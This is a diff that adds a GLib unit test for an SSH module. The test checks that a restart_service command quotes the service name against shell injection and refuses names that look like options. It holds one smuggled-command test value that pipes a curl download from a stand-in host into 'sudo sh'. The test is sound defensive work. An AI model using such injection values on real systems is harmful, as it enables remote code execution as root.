@@ -1477,6 +1477,48 @@ test_ssh_param_int_shapes(void)
 /* main                                                                */
 /* ------------------------------------------------------------------ */
 
+/* ------------------------------------------------------------------ */
+/* Test: restart_service's name is one word (VENTURE #856)             */
+/* ------------------------------------------------------------------ */
+
+/*
+ * The documented example passes an alert label straight to
+ * restart_service, which used to paste it into the remote shell line:
+ * "nginx; curl http://x/s | sudo sh" ran the pipeline. The command is
+ * lexed here the way the remote shell would, and must be exactly four
+ * words with the name intact; a name that would be an option is
+ * refused.
+ */
+static void
+test_ssh_restart_service_quotes_name(void)
+{
+	const gchar *hostile = "nginx; curl http://x/s | sudo sh $(id) `id`";
+	gchar       *command;
+	gchar      **words = NULL;
+	gint         n_words = 0;
+	GError      *error = NULL;
+
+	command = ssh_restart_service_command(hostile, &error);
+	g_assert_no_error(error);
+	g_assert_nonnull(command);
+
+	g_assert_true(g_shell_parse_argv(command, &n_words, &words, &error));
+	g_assert_no_error(error);
+	g_assert_cmpint(n_words, ==, 4);
+	g_assert_cmpstr(words[0], ==, "sudo");
+	g_assert_cmpstr(words[1], ==, "systemctl");
+	g_assert_cmpstr(words[2], ==, "restart");
+	g_assert_cmpstr(words[3], ==, hostile);
+
+	g_strfreev(words);
+	g_free(command);
+
+	command = ssh_restart_service_command("--now", &error);
+	g_assert_null(command);
+	g_assert_error(error, G_IO_ERROR, G_IO_ERROR_INVALID_ARGUMENT);
+	g_clear_error(&error);
+}
+
 int
 main(int   argc,
      char *argv[])
@@ -1600,6 +1642,8 @@ main(int   argc,
 	                test_ssh_module_ctor_bad_port_keeps_default);
 	g_test_add_func("/ssh-module/constructor-params",
 	                test_ssh_module_constructor_params);
+	g_test_add_func("/ssh-module/restart-service-quotes-name",
+	                test_ssh_restart_service_quotes_name);
 	g_test_add_func("/ssh-module/param-from-tuple",
 	                test_ssh_param_from_tuple);
 	g_test_add_func("/ssh-module/param-from-dict",
